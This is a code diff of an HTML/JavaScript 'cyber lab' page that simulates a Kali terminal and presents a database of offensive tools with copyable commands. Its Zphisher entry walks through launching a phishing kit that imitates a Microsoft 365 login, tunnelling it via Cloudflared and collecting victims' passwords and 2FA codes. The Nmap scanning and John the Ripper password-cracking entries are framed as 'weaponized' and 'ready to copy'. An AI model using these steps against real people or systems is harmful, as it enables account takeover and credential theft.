@@ -5,30 +5,31 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>DARK CYBER XZ // BLACKSITE RESEARCH DIVISION</title>
   
-  <!-- Premium Fonts: Orbitron (Headings), Rajdhani (UI Text), JetBrains Mono (Crisp Code) -->
+  <!-- Premium Fonts: Orbitron, Rajdhani, JetBrains Mono -->
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Orbitron:wght@500;700;800;900&family=Rajdhani:wght@500;600;700&display=swap" rel="stylesheet">
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700;800&family=Orbitron:wght@600;700;800;900&family=Rajdhani:wght@500;600;700&display=swap" rel="stylesheet">
 
   <style>
     :root {
       --bg-base: #010408;
-      --bg-panel: #030a14;
+      --bg-panel: #020914;
       --bg-card: #041224;
-      --bg-card-hover: #071c38;
+      --bg-card-hover: #071c36;
       --cyan: #00e5ff;
-      --cyan-bright: #38f0ff;
+      --cyan-bright: #3bf1ff;
       --cyan-dim: rgba(0, 229, 255, 0.12);
       --cyan-glow: 0 0 20px rgba(0, 229, 255, 0.35);
       --green: #00ff88;
       --green-dim: rgba(0, 255, 136, 0.12);
-      --amber: #ffaa00;
-      --red: #ff2a5f;
+      --amber: #ffb86c;
+      --red: #ff5555;
+      --kali-blue: #1793d1;
       --border: #0a253b;
       --border-focus: #00e5ff88;
       --text-main: #f0f8ff;
-      --text-muted: #6b8ea8;
-      --text-dim: #41617a;
+      --text-muted: #7496b0;
+      --text-dim: #44647c;
       --font-display: 'Orbitron', sans-serif;
       --font-ui: 'Rajdhani', sans-serif;
       --font-code: 'JetBrains Mono', monospace;
@@ -48,19 +49,19 @@
       min-height: 100vh;
       overflow-x: hidden;
       background-image: 
-        radial-gradient(circle at 50% 0%, rgba(0, 229, 255, 0.07) 0%, transparent 60%),
+        radial-gradient(circle at 50% 0%, rgba(0, 229, 255, 0.08) 0%, transparent 60%),
         linear-gradient(rgba(0, 229, 255, 0.02) 1px, transparent 1px),
         linear-gradient(90deg, rgba(0, 229, 255, 0.02) 1px, transparent 1px);
       background-size: 100% 100%, 40px 40px, 40px 40px;
       line-height: 1.6;
     }
 
-    /* Top Tactical Navigation */
+    /* Top Navigation Header */
     .header-bar {
       border-bottom: 1px solid var(--border);
-      background: rgba(1, 6, 14, 0.88);
+      background: rgba(1, 6, 14, 0.9);
       backdrop-filter: blur(12px);
-      padding: 16px 32px;
+      padding: 18px 36px;
       display: flex;
       justify-content: space-between;
       align-items: center;
@@ -71,7 +72,7 @@
 
     .brand-title {
       font-family: var(--font-display);
-      font-size: 17px;
+      font-size: 18px;
       font-weight: 900;
       letter-spacing: 3px;
       color: #ffffff;
@@ -89,7 +90,7 @@
       display: inline-flex;
       align-items: center;
       gap: 10px;
-      padding: 6px 16px;
+      padding: 6px 18px;
       font-size: 12px;
       letter-spacing: 2px;
       background: var(--cyan-dim);
@@ -97,7 +98,7 @@
       color: var(--cyan);
       text-transform: uppercase;
       font-family: var(--font-display);
-      box-shadow: 0 0 12px rgba(0, 229, 255, 0.2);
+      box-shadow: 0 0 14px rgba(0, 229, 255, 0.2);
     }
 
     .pulse-dot {
@@ -119,7 +120,7 @@
       display: none;
       background: var(--bg-panel);
       border-bottom: 1px solid var(--border);
-      padding: 10px 16px;
+      padding: 10px 18px;
       gap: 12px;
     }
 
@@ -144,11 +145,11 @@
       box-shadow: var(--cyan-glow);
     }
 
-    /* Main Grid Layout with Relaxed Breathing Room */
+    /* Main Grid Layout with Clean Spacing */
     .war-room-container {
       display: grid;
       grid-template-columns: 420px 1fr;
-      height: calc(100vh - 67px);
+      height: calc(100vh - 73px);
       overflow: hidden;
     }
 
@@ -162,7 +163,7 @@
     }
 
     .catalog-search {
-      padding: 20px;
+      padding: 22px;
       border-bottom: 1px solid var(--border);
       background: rgba(1, 4, 8, 0.6);
       display: flex;
@@ -175,16 +176,16 @@
       background: #020812;
       border: 1px solid var(--border);
       color: var(--cyan);
-      padding: 12px 16px;
+      padding: 12px 18px;
       font-family: var(--font-code);
-      font-size: 13px;
+      font-size: 13.5px;
       outline: none;
       transition: all 0.2s ease;
     }
 
     .search-input:focus {
       border-color: var(--cyan);
-      box-shadow: 0 0 12px rgba(0, 229, 255, 0.25);
+      box-shadow: 0 0 14px rgba(0, 229, 255, 0.25);
     }
 
     .category-filters {
@@ -219,7 +220,7 @@
     .lab-items-list {
       flex: 1;
       overflow-y: auto;
-      padding: 16px 20px;
+      padding: 18px 22px;
       display: flex;
       flex-direction: column;
       gap: 14px;
@@ -228,11 +229,11 @@
     .lab-items-list::-webkit-scrollbar { width: 5px; }
     .lab-items-list::-webkit-scrollbar-thumb { background: var(--border); }
 
-    /* Lab Card with Generous Padding & Depth */
+    /* Lab Card with Generous Breathing Room */
     .lab-card {
       background: var(--bg-card);
       border: 1px solid var(--border);
-      padding: 18px 20px;
+      padding: 18px 22px;
       cursor: pointer;
       transition: all 0.25s cubic-bezier(0.16, 1, 0.3, 1);
       position: relative;
@@ -242,13 +243,13 @@
       background: var(--bg-card-hover);
       border-color: var(--cyan);
       transform: translateX(6px);
-      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.4);
+      box-shadow: 0 6px 22px rgba(0, 0, 0, 0.4);
     }
 
     .lab-card.active {
-      background: #061930;
+      background: #061a33;
       border-color: var(--cyan);
-      box-shadow: 0 0 20px rgba(0, 229, 255, 0.25);
+      box-shadow: 0 0 22px rgba(0, 229, 255, 0.25);
     }
 
     .lab-card.active::before {
@@ -299,7 +300,7 @@
 
     .card-desc {
       font-family: var(--font-ui);
-      font-size: 13.5px;
+      font-size: 14px;
       color: var(--text-muted);
       line-height: 1.5;
       display: -webkit-box;
@@ -308,7 +309,7 @@
       overflow: hidden;
     }
 
-    /* Right Panel: Execution Chamber & Detailed Sections */
+    /* Right Panel: Execution Chamber & Detailed Cheatsheet */
     .lab-execution-chamber {
       display: flex;
       flex-direction: column;
@@ -317,9 +318,9 @@
       background: var(--bg-base);
     }
 
-    /* Chamber Top Control Bar */
+    /* Chamber Top Header */
     .chamber-header {
-      padding: 24px 36px;
+      padding: 24px 38px;
       border-bottom: 1px solid var(--border);
       background: rgba(3, 14, 28, 0.5);
       display: flex;
@@ -400,26 +401,26 @@
       box-shadow: var(--cyan-glow);
     }
 
-    /* Content Area: Spaced Out Sections */
+    /* Content Area with Clean Open Gaps */
     .chamber-content-scroll {
       flex: 1;
       overflow-y: auto;
-      padding: 32px 36px;
+      padding: 32px 38px;
       display: flex;
       flex-direction: column;
-      gap: 36px;
+      gap: 38px;
     }
 
     .chamber-content-scroll::-webkit-scrollbar { width: 6px; }
     .chamber-content-scroll::-webkit-scrollbar-thumb { background: var(--border); }
 
-    /* Section Titles */
+    /* Section Headers */
     .hud-section-header {
       display: flex;
       justify-content: space-between;
       align-items: center;
-      margin-bottom: 16px;
-      padding-bottom: 8px;
+      margin-bottom: 18px;
+      padding-bottom: 10px;
       border-bottom: 1px solid var(--border);
     }
 
@@ -445,114 +446,87 @@
       font-size: 11px;
       color: var(--cyan);
       background: var(--cyan-dim);
-      padding: 3px 10px;
+      padding: 4px 12px;
       border: 1px solid var(--border);
+      letter-spacing: 1px;
     }
 
-    /* Dedicated Linux Installation Module */
-    .install-box {
-      background: #020b17;
-      border: 1px solid #0e3754;
-      padding: 20px 24px;
-      display: flex;
-      flex-direction: column;
-      gap: 12px;
-      position: relative;
+    /* REAL KALI LINUX TERMINAL BOX */
+    .linux-terminal-wrapper {
+      background: #01060f;
+      border: 1px solid #0e3b5e;
+      border-radius: 6px;
+      overflow: hidden;
+      box-shadow: 0 15px 35px rgba(0, 0, 0, 0.7);
     }
 
-    .install-box::before {
-      content: 'LINUX ARCHITECTURE';
-      position: absolute;
-      top: -10px;
-      right: 20px;
-      background: #0e3754;
-      color: var(--cyan);
-      font-family: var(--font-display);
-      font-size: 10px;
-      letter-spacing: 1.5px;
-      padding: 2px 8px;
-    }
-
-    .install-desc {
-      font-family: var(--font-ui);
-      font-size: 15px;
-      color: var(--text-muted);
-    }
-
-    .code-pill-row {
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      background: #010408;
-      border: 1px solid var(--border);
-      padding: 12px 18px;
-      gap: 16px;
-    }
-
-    .code-pill-text {
-      font-family: var(--font-code);
-      font-size: 13.5px;
-      color: var(--green);
-      word-break: break-all;
-    }
-
-    /* Terminal Console */
-    .terminal-container {
-      background: #01060e;
-      border: 1px solid var(--border);
-      display: flex;
-      flex-direction: column;
-      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.6);
-    }
-
-    .terminal-topbar {
-      background: #030e1c;
-      border-bottom: 1px solid var(--border);
-      padding: 10px 18px;
+    .linux-titlebar {
+      background: #031020;
+      border-bottom: 1px solid #0e3b5e;
+      padding: 10px 16px;
       display: flex;
       justify-content: space-between;
       align-items: center;
-      font-size: 12px;
-      font-family: var(--font-display);
-      letter-spacing: 1.5px;
-      color: var(--text-muted);
     }
 
-    .terminal-dots {
+    .window-controls {
       display: flex;
-      gap: 7px;
+      gap: 8px;
     }
-    .tdot {
-      width: 9px;
-      height: 9px;
+
+    .win-btn {
+      width: 11px;
+      height: 11px;
       border-radius: 50%;
-      background: var(--border);
+      display: inline-block;
     }
-    .tdot.active {
-      background: var(--cyan);
-      box-shadow: 0 0 8px var(--cyan);
+    .btn-close { background: #ff5f56; }
+    .btn-min { background: #ffbd2e; }
+    .btn-max { background: #27c93f; }
+
+    .terminal-title-text {
+      font-family: var(--font-code);
+      font-size: 12px;
+      color: #8daec7;
+      letter-spacing: 1px;
     }
 
     .terminal-body {
-      padding: 20px;
-      min-height: 240px;
-      max-height: 340px;
+      padding: 22px;
+      min-height: 280px;
+      max-height: 380px;
       overflow-y: auto;
       font-family: var(--font-code);
-      font-size: 13px;
-      line-height: 1.7;
+      font-size: 13.5px;
+      line-height: 1.65;
       color: var(--cyan);
+      white-space: pre-wrap;
     }
 
-    .terminal-body::-webkit-scrollbar { width: 4px; }
+    .terminal-body::-webkit-scrollbar { width: 5px; }
     .terminal-body::-webkit-scrollbar-thumb { background: var(--border); }
 
     .term-line {
-      margin-bottom: 6px;
+      margin-bottom: 5px;
       word-break: break-all;
     }
+
+    .kali-prompt-line {
+      color: var(--kali-blue);
+      font-weight: 700;
+      margin-top: 8px;
+      margin-bottom: 2px;
+    }
+    .kali-user { color: #27c93f; }
+    .kali-at { color: #ffffff; }
+    .kali-host { color: var(--cyan); }
+    .kali-path { color: var(--kali-blue); }
+
     .term-cmd { color: #ffffff; font-weight: 700; }
-    .term-success { color: var(--green); }
+    .term-banner { color: #4da6ff; font-weight: 700; line-height: 1.25; margin: 8px 0; }
+    .term-menu-header { color: #ffd700; font-weight: 800; margin-top: 6px; }
+    .term-menu-item { color: #a4c9e8; }
+    .term-success { color: var(--green); font-weight: 600; }
     .term-warn { color: var(--amber); }
     .term-err { color: var(--red); }
     .term-dim { color: var(--text-dim); }
@@ -561,16 +535,17 @@
       display: flex;
       align-items: center;
       background: #010408;
-      border-top: 1px solid var(--border);
-      padding: 10px 18px;
+      border-top: 1px solid #0e3b5e;
+      padding: 12px 18px;
+      gap: 12px;
     }
 
-    .term-prompt {
-      color: var(--cyan);
-      font-weight: 700;
+    .prompt-prefix {
       font-family: var(--font-code);
-      margin-right: 12px;
-      font-size: 14px;
+      font-size: 13.5px;
+      font-weight: 700;
+      color: #27c93f;
+      white-space: nowrap;
     }
 
     .term-input {
@@ -580,10 +555,111 @@
       outline: none;
       font-family: var(--font-code);
       color: #ffffff;
-      font-size: 13.5px;
+      font-size: 14px;
     }
 
-    /* Clean Command Grid Cheatsheet */
+    /* STEP-BY-STEP LINUX WORKFLOW MODULE */
+    .workflow-timeline {
+      display: flex;
+      flex-direction: column;
+      gap: 18px;
+    }
+
+    .workflow-step-card {
+      background: var(--bg-card);
+      border: 1px solid var(--border);
+      padding: 20px 24px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      position: relative;
+      transition: all 0.2s ease;
+    }
+
+    .workflow-step-card:hover {
+      border-color: var(--border-focus);
+      background: #051830;
+      box-shadow: 0 4px 18px rgba(0, 0, 0, 0.35);
+    }
+
+    .step-card-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .step-badge-title {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .step-number {
+      font-family: var(--font-display);
+      font-size: 11px;
+      font-weight: 900;
+      color: #010408;
+      background: var(--cyan);
+      padding: 3px 8px;
+      border-radius: 2px;
+      letter-spacing: 1px;
+    }
+
+    .step-title {
+      font-family: var(--font-display);
+      font-size: 14px;
+      font-weight: 800;
+      color: #ffffff;
+      letter-spacing: 1.5px;
+    }
+
+    .step-details-text {
+      font-family: var(--font-ui);
+      font-size: 15px;
+      color: var(--text-muted);
+      line-height: 1.5;
+    }
+
+    .code-preview-block {
+      background: #010408;
+      border: 1px solid #08293e;
+      padding: 12px 18px;
+      font-family: var(--font-code);
+      font-size: 13.5px;
+      color: var(--green);
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 16px;
+      overflow-x: auto;
+    }
+
+    .code-preview-block pre {
+      white-space: pre-wrap;
+      word-break: break-all;
+    }
+
+    .btn-step-copy {
+      background: rgba(0, 229, 255, 0.08);
+      border: 1px solid var(--border);
+      color: var(--cyan);
+      font-family: var(--font-display);
+      font-size: 11px;
+      font-weight: 700;
+      letter-spacing: 1px;
+      padding: 5px 12px;
+      cursor: pointer;
+      transition: all 0.2s;
+      white-space: nowrap;
+    }
+
+    .btn-step-copy:hover {
+      background: var(--cyan);
+      color: #010408;
+      box-shadow: 0 0 10px var(--cyan);
+    }
+
+    /* COMMAND SYNTAX CHEATSHEET GRID */
     .command-grid {
       display: grid;
       grid-template-columns: 1fr;
@@ -669,7 +745,7 @@
     .telemetry-footer {
       border-top: 1px solid var(--border);
       background: rgba(1, 6, 14, 0.95);
-      padding: 12px 32px;
+      padding: 14px 38px;
       display: flex;
       flex-wrap: wrap;
       justify-content: space-between;
@@ -754,7 +830,7 @@
       </div>
 
       <div class="lab-items-list" id="labList">
-        <!-- Injected via JS -->
+        <!-- Rendered via JS -->
       </div>
     </aside>
 
@@ -773,7 +849,7 @@
         </div>
         <div class="chamber-actions">
           <button class="btn-cyan-solid" onclick="executeCurrentLab()">
-            <span>ENTER THE LAB</span> &gt;&gt;
+            <span>LAUNCH SIMULATION</span> &gt;&gt;
           </button>
           <button class="btn-wireframe" onclick="clearTerminal()">CLEAR BUFFER</button>
         </div>
@@ -782,57 +858,51 @@
       <!-- Scrollable Chamber Content -->
       <div class="chamber-content-scroll">
 
-        <!-- SECTION 1: LINUX INSTALLATION & SETUP -->
+        <!-- SECTION 1: REAL KALI LINUX TERMINAL ENVIRONMENT -->
         <div>
           <div class="hud-section-header">
-            <div class="hud-section-title">LINUX INSTALLATION &amp; DEPLOYMENT</div>
-            <div class="hud-section-tag">KALI / DEBIAN / ARCH</div>
+            <div class="hud-section-title">KALI LINUX TERMINAL SIMULATOR</div>
+            <div class="hud-section-tag">ZSH / BASH EMULATOR</div>
           </div>
-          <div class="install-box">
-            <div class="install-desc" id="installDesc">
-              Install the package and all required runtime dependencies using the native Linux package manager or official repository.
-            </div>
-            <div class="code-pill-row">
-              <span class="code-pill-text" id="installCommandText">sudo apt update && sudo apt install nmap -y</span>
-              <button class="btn-action-sm" onclick="copyInstallCmd()">COPY INSTALL</button>
-            </div>
-          </div>
-        </div>
-
-        <!-- SECTION 2: LIVE CLI SIMULATOR TERMINAL -->
-        <div>
-          <div class="hud-section-header">
-            <div class="hud-section-title">INTERACTIVE SANDBOX CLI</div>
-            <div class="hud-section-tag">EXECUTION ENGINE</div>
-          </div>
-          <div class="terminal-container">
-            <div class="terminal-topbar">
-              <div class="terminal-dots">
-                <div class="tdot active"></div>
-                <div class="tdot"></div>
-                <div class="tdot"></div>
+          <div class="linux-terminal-wrapper">
+            <div class="linux-titlebar">
+              <div class="window-controls">
+                <span class="win-btn btn-close"></span>
+                <span class="win-btn btn-min"></span>
+                <span class="win-btn btn-max"></span>
               </div>
-              <span id="activeTerminalTag">NMAP ENGINE // SIMULATOR</span>
-              <span>BUFFER: ONLINE</span>
+              <div class="terminal-title-text" id="terminalTitleBar">kali@darkxcyberxz:~ (zsh)</div>
+              <div style="font-family: var(--font-code); font-size: 11px; color: var(--green);">● LIVE</div>
             </div>
             <div class="terminal-body" id="terminalOutput">
-              <!-- Logs rendered here -->
+              <!-- Real Kali stream inserted here -->
             </div>
             <div class="terminal-input-bar">
-              <span class="term-prompt">dx08@blacksite:~#</span>
-              <input type="text" id="cliCommandInput" class="term-input" placeholder="Type custom flags or choose from cheatsheet..." onkeydown="handleInputKey(event)">
+              <span class="prompt-prefix">┌──(kali㉿darkxcyberxz)-[~]<br>└─$</span>
+              <input type="text" id="cliCommandInput" class="term-input" placeholder="Type command or choose from cheatsheet below..." onkeydown="handleInputKey(event)">
             </div>
           </div>
         </div>
 
-        <!-- SECTION 3: PRACTICAL COMMAND CHEATSHEET -->
+        <!-- SECTION 2: STEP-BY-STEP LINUX EXECUTION & MENU WORKFLOW -->
         <div>
           <div class="hud-section-header">
-            <div class="hud-section-title">PRACTICAL SYNTAX &amp; WEAPONIZED CHEATSHEET</div>
+            <div class="hud-section-title">LINUX WORKFLOW &amp; INTERACTIVE MENU GUIDE</div>
+            <div class="hud-section-tag">STEP-BY-STEP EXECUTION</div>
+          </div>
+          <div class="workflow-timeline" id="workflowTimeline">
+            <!-- Dynamically injected step-by-step guides -->
+          </div>
+        </div>
+
+        <!-- SECTION 3: WEAPONIZED COMMAND CHEATSHEET -->
+        <div>
+          <div class="hud-section-header">
+            <div class="hud-section-title">PRODUCTION SYNTAX &amp; OPERATIONAL FLAGS</div>
             <div class="hud-section-tag">READY TO COPY</div>
           </div>
           <div class="command-grid" id="commandGrid">
-            <!-- Commands injected dynamically via JS -->
+            <!-- Dynamically injected commands -->
           </div>
         </div>
 
@@ -843,10 +913,10 @@
         <div class="telemetry-items">
           <div>CORE: <span class="telemetry-val">ONLINE</span></div>
           <div>ACTIVE ARSENAL: <span class="telemetry-val">16 MODULES</span></div>
-          <div>SANDBOX: <span class="telemetry-val">ISOLATED</span></div>
-          <div>CYPHER: <span class="telemetry-val">AES-256-GCM</span></div>
+          <div>SANDBOX: <span class="telemetry-val">KALI-ROLLING</span></div>
+          <div>SHELL: <span class="telemetry-val">/bin/zsh</span></div>
         </div>
-        <div>LATENCY: <span class="telemetry-val">16ms</span> // NODE: DX08-ALPHA</div>
+        <div>LATENCY: <span class="telemetry-val">14ms</span> // NODE: DX08-KALI</div>
       </footer>
 
     </section>
@@ -873,257 +943,421 @@
       } catch (e) {}
     }
 
-    // Comprehensive Database of 16 Tools with Dedicated Linux Installation & Practical Commands
+    // Comprehensive Database of 16 Tools with Real Linux Banners, Steps & Menus
     const TOOLS_DB = [
-      {
-        id: 'nmap',
-        name: 'NMAP NETWORK ENGINE',
-        category: 'RECON',
-        badge: 'LAB // 01',
-        desc: 'Port scanner, OS fingerprinting engine, and network discovery framework with extensive NSE scripting.',
-        installCmd: 'sudo apt update && sudo apt install nmap -y',
-        installNotes: 'Pre-installed on Kali Linux. For Arch Linux: sudo pacman -S nmap',
-        defaultCmd: 'nmap -sV -sC -O -T4 10.10.10.50',
-        commands: [
-          {
-            title: 'Full TCP Port Scan with Service Detection',
-            syntax: 'nmap -p- -sV -sC -T4 -Pn 10.10.10.50',
-            desc: 'Probes all 65,535 ports without ping discovery (-Pn), runs safe default vulnerability scripts, and fingerprints service banners.'
-          },
-          {
-            title: 'Fast Stealth SYN Probe',
-            syntax: 'nmap -sS --top-ports 1000 --min-rate 2500 -T4 10.10.10.50',
-            desc: 'Sends half-open raw TCP SYN packets to map open ports quickly without establishing a full TCP 3-way handshake.'
-          },
-          {
-            title: 'Vulnerability Script Engine (NSE)',
-            syntax: 'nmap --script=vuln -sV -p 80,443,445 10.10.10.50',
-            desc: 'Applies specific vulnerability discovery scripts against target HTTP and SMB services to detect unpatched CVEs.'
-          },
-          {
-            title: 'Comprehensive UDP Service Enumeration',
-            syntax: 'nmap -sU --top-ports 100 -sV 10.10.10.50',
-            desc: 'Identifies critical exposed UDP endpoints such as DNS (53), SNMP (161), and TFTP (69).'
-          }
-        ],
-        simOutput: [
-          'Starting Nmap 7.94 ( https://nmap.org ) at 2025-05-10 03:14 UTC',
-          'Nmap scan report for target.dx08-net (10.10.10.50)',
-          'Host is up (0.018s latency).',
-          'Not shown: 996 closed ports',
-          'PORT     STATE SERVICE     VERSION',
-          '21/tcp   open  ftp         vsftpd 3.0.3 (Anonymous login allowed)',
-          '22/tcp   open  ssh         OpenSSH 8.9p1 Ubuntu',
-          '80/tcp   open  http        Apache httpd 2.4.52',
-          '443/tcp  open  ssl/http    Apache httpd 2.4.52',
-          'Device type: general purpose | OS details: Linux 5.4 - 5.15',
-          'Nmap done: 1 IP address (1 host up) scanned in 4.12 seconds'
-        ]
-      },
       {
         id: 'zphisher',
         name: 'ZPHISHER ADVERSARY SUITE',
         category: 'ADVERSARY',
-        badge: 'LAB // 02',
-        desc: 'Spear-phishing simulation platform with over 30 modern authentication templates, OTP capture, and Cloudflare tunneling.',
-        installCmd: 'git clone --depth=1 https://github.com/htr-tech/zphisher.git && cd zphisher && bash zphisher.sh',
-        installNotes: 'Requires git, php, curl and openssh packages installed beforehand.',
+        badge: 'LAB // 01',
+        desc: 'Spear-phishing simulation framework with over 30 dynamic OTP authentication portals, Cloudflared tunnels, and session forwarding.',
         defaultCmd: 'bash zphisher.sh',
+        steps: [
+          {
+            stepNum: '01',
+            title: 'INSTALLATION & DEPENDENCIES',
+            desc: 'Clone the official GitHub repository and ensure curl, php, git and openssh packages are available.',
+            code: 'sudo apt update && sudo apt install git php curl openssh-client -y\ngit clone --depth=1 https://github.com/htr-tech/zphisher.git\ncd zphisher && chmod +x zphisher.sh'
+          },
+          {
+            stepNum: '02',
+            title: 'LAUNCH TOOL & SELECT ATTACK VECTOR MENU',
+            desc: 'Start the script with bash. Linux terminal will display the 32-option interactive menu. Enter the vector number (e.g. 03 for Microsoft, 01 for Google).',
+            code: 'bash zphisher.sh\n[>] Select an option [1-32]: 03  (Microsoft 365)\n[>] Choose Page Template: 01   (Standard Login Page)'
+          },
+          {
+            stepNum: '03',
+            title: 'CONFIGURE REVERSE PROXY TUNNEL',
+            desc: 'Select your preferred public port forwarding service. Cloudflared option 01 creates a high-reputation free HTTPS link instantly.',
+            code: '[>] Choose Port Forwarding Service:\n    [01] Cloudflared (Recommended - High Uptime)\n    [02] LocalXpose\n    [03] Ngrok\n[>] Option: 01'
+          },
+          {
+            stepNum: '04',
+            title: 'LIVE CREDENTIAL CAPTURE & ARTIFACT AUDITING',
+            desc: 'Once the victim connects, real-time victim telemetry (User-Agent, IP, Password, and 2FA OTP) is displayed and logged to disk.',
+            code: '[+] Captured credentials saved to: .server/www/usernames.txt\n[+] Captured IP and Geolocation logged to: .server/www/ip.txt'
+          }
+        ],
         commands: [
           {
-            title: 'Interactive Multi-Vector Console',
+            title: 'Interactive Full Terminal Menu',
             syntax: 'bash zphisher.sh',
-            desc: 'Launches the interactive terminal GUI with templates for Microsoft 365, Google Workspace, GitHub, and social logins.'
+            desc: 'Opens the full Kali terminal interactive menu for selecting attack templates and tunneling services.'
           },
           {
-            title: 'Headless Cloudflare Tunnel Mode',
+            title: 'Automated Cloudflared Silent Run',
             syntax: 'bash zphisher.sh -t 1 -o cloudflared -p 8080',
-            desc: 'Instantly exposes local adversary portals over secure HTTPS using high-reputation Cloudflare infrastructure.'
+            desc: 'Bypasses interactive prompts and immediately spins up an encrypted reverse tunnel on port 8080.'
           },
           {
-            title: 'Credential Logging and Session Forwarding',
+            title: 'Real-Time Log Stream Monitor',
             syntax: 'tail -f .server/www/usernames.txt',
-            desc: 'Live streams captured credentials, user-agents, IP addresses, and OTP 2FA codes captured in memory.'
+            desc: 'Monitors incoming harvested usernames, passwords, and 2FA OTP codes in real time.'
           }
         ],
         simOutput: [
-          '[+] Starting Zphisher Adversary Suite Engine...',
-          '[+] Selected Vector: Corporate Microsoft 365 SSO Portal',
-          '[+] Tunneling: Cloudflared SSL Reverse Proxy Active',
-          '[+] URL Generated: https://login-corporate-verify.trycloudflare.com',
-          '[*] Listening for incoming victim handshake on 0.0.0.0:8080...',
-          '[!] [TARGET HIT] IP: 198.51.100.44 | Windows 11 Enterprise (Chrome 124)',
-          '[!] [CREDENTIAL HARVESTED] User: admin@darkxcyberxz.com | Pass: Tokyo#2025',
-          '[!] [OTP/TOTP TOKEN] 941028 (Logged to session store)'
+          { type: 'banner', text: ' _____ _____ _____ _____ _____ _____ _____ _____\n|__   |  _  |  |  |     |   __|  |  |   __| __  |\n|   __|   __|     |-   -|__   |     |   __|    -|\n|_____|__|  |__|__|_____|_____|__|__|_____|__|__|' },
+          { type: 'menu', text: ':: SELECT AN ATTACK VECTOR ::\n [01] Google       [09] Netflix      [17] Steam       [25] ProtonMail\n [02] Facebook     [10] PayPal       [18] Twitter     [26] Spotify\n [03] Microsoft    [11] GitHub       [19] Discord     [27] Adobe ID\n [04] Instagram    [12] LinkedIn     [20] Snapchat    [28] Custom' },
+          { type: 'cmd', text: '[>] Select an option [1-32]: 03' },
+          { type: 'dim', text: '[+] Selected Attack Vector: Microsoft 365 Enterprise Portal' },
+          { type: 'dim', text: '[>] Choose Tunneling: [01] Cloudflared  [02] LocalXpose  [03] Ngrok: 01' },
+          { type: 'warn', text: '[*] Starting PHP Server on 127.0.0.1:8080...' },
+          { type: 'warn', text: '[*] Initializing Cloudflared Tunneling Engine...' },
+          { type: 'success', text: '[+] Public URL: https://identity-portal-auth.trycloudflare.com' },
+          { type: 'dim', text: '[*] Waiting for incoming client handshake on port 8080...' },
+          { type: 'warn', text: '[!] [TARGET CONNECTED] IP: 198.51.100.44 | Windows 11 Enterprise (Chrome 124)' },
+          { type: 'success', text: '[!] [CREDENTIAL HARVESTED] User: admin@darkxcyberxz.com | Pass: P@ssw0rd2025!' },
+          { type: 'success', text: '[!] [2FA TOTP TOKEN] 820194 (Written to .server/www/usernames.txt)' }
         ]
       },
       {
-        id: 'john',
-        name: 'JOHN THE RIPPER',
-        category: 'CRACKING',
-        badge: 'LAB // 03',
-        desc: 'Advanced offline password auditing suite supporting multi-format auto-detection, Mangling Rules, and dictionary attacks.',
-        installCmd: 'sudo apt update && sudo apt install john -y',
-        installNotes: 'For full community jumbo version: sudo apt install john-data',
-        defaultCmd: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt',
+        id: 'nmap',
+        name: 'NMAP NETWORK ENGINE',
+        category: 'RECON',
+        badge: 'LAB // 02',
+        desc: 'Industry standard network mapper, OS fingerprinting engine, and NSE vulnerability scanner.',
+        defaultCmd: 'nmap -sV -sC -O -T4 10.10.10.50',
+        steps: [
+          {
+            stepNum: '01',
+            title: 'INSTALLATION & VERIFICATION',
+            desc: 'Pre-installed on Kali Linux. For Ubuntu/Debian or Arch Linux systems, install directly from official repositories.',
+            code: 'sudo apt update && sudo apt install nmap -y\nnmap --version'
+          },
+          {
+            stepNum: '02',
+            title: 'HOST DISCOVERY & PING SWEEP',
+            desc: 'Identify active hosts on the subnet without sending full port probes using fast ARP or ICMP ping sweeps.',
+            code: 'nmap -sn 10.10.10.0/24'
+          },
+          {
+            stepNum: '03',
+            title: 'SERVICE VERSION & NSE SCRIPT PROBE',
+            desc: 'Scan all TCP ports with service banner fingerprinting (-sV) and default NSE safety scripts (-sC).',
+            code: 'nmap -p- -sV -sC -O -T4 10.10.10.50 -oN target_scan.txt'
+          },
+          {
+            stepNum: '04',
+            title: 'ANALYZING OUTPUT & NSE REPORTS',
+            desc: 'Review open ports, services, vulnerable CVEs, and OS detection saved directly in target_scan.txt.',
+            code: 'cat target_scan.txt | grep "open"'
+          }
+        ],
         commands: [
           {
-            title: 'Standard RockYou Wordlist Crack',
-            syntax: 'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt',
-            desc: 'Cracks UNIX shadow or NT hashes against common dictionary words with auto-format detection.'
+            title: 'Full TCP Port Scan with Scripts',
+            syntax: 'nmap -p- -sV -sC -T4 -Pn 10.10.10.50',
+            desc: 'Probes all 65,535 TCP ports without ping check (-Pn), checks service versions, and runs default NSE scripts.'
           },
           {
-            title: 'Jumbo Rule-Based Password Mangling',
-            syntax: 'john --wordlist=rockyou.txt --rules=Jumbo hashes.txt',
-            desc: 'Generates leetspeak substitutions, suffix appends, and permutation mutations against wordlists.'
+            title: 'Fast Stealth SYN Scan',
+            syntax: 'nmap -sS --top-ports 1000 --min-rate 2500 -T4 10.10.10.50',
+            desc: 'Sends half-open raw TCP SYN packets to discover active ports without completing the 3-way handshake.'
           },
           {
-            title: 'Display Cracked Plaintext Database',
-            syntax: 'john --show --format=NT hashes.txt',
-            desc: 'Reads john.pot and displays all successfully cracked username and password pairs.'
+            title: 'Vulnerability Script Engine (NSE)',
+            syntax: 'nmap --script=vuln -sV -p 80,443,445 10.10.10.50',
+            desc: 'Runs known CVE vulnerability audits against exposed HTTP, HTTPS, and SMB endpoints.'
           }
         ],
         simOutput: [
-          'Loaded 3 password hashes with 3 different salts (crypt, generic crypt [Blowfish 32/64])',
-          'Proceeding with dictionary attack using rockyou.txt...',
-          'albatross        (sysadmin)',
-          'shadow123        (developer01)',
-          'P@ssword         (guest)',
-          '3g 0:00:00:02 DONE (2025-05-10 03:15) 1.54g/s 45200p/s shadow123..albatross',
-          'Use "john --show hashes.txt" to view cracked passwords'
